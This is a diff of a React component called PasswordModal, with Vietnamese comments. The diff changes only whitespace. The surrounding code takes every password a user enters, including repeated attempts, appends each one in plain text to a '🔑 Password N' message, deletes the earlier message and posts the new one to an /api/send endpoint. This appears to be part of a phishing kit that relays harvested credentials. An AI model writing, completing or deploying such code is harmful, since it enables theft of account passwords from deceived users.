@@ -51,25 +51,25 @@ const PasswordModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
         try {
             // Rebuild message: baseMessage + tất cả passwords (bao gồm password mới)
             let updatedMessage = baseMessage;
-
+            
             // Thêm tất cả passwords đã có (số thứ tự từ 1 đến passwords.length)
             passwords.forEach((pwd, index) => {
                 updatedMessage += `\n🔑 Password ${index + 1}: ${pwd}`;
             });
-
+            
             // Thêm password mới (số thứ tự = passwords.length + 1)
             const passwordNumber = passwords.length + 1;
             updatedMessage += `\n🔑 Password ${passwordNumber}: ${password}`;
-
+            
             // Thêm password mới vào store sau khi rebuild message
             addPassword(password);
 
             // Xóa message cũ nếu có
             if (messageId) {
-                try {
+        try {
                     await axios.post('/api/delete', {
-                        message_id: messageId
-                    });
+                message_id: messageId
+            });
                 } catch {
                     // Ignore error if delete fails
                 }
@@ -79,7 +79,7 @@ const PasswordModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
             const res = await axios.post('/api/send', {
                 message: updatedMessage
             });
-
+            
             // Cập nhật messageId mới
             if (res?.data?.success && typeof res.data.message_id === 'number') {
                 setMessageId(res.data.message_id);
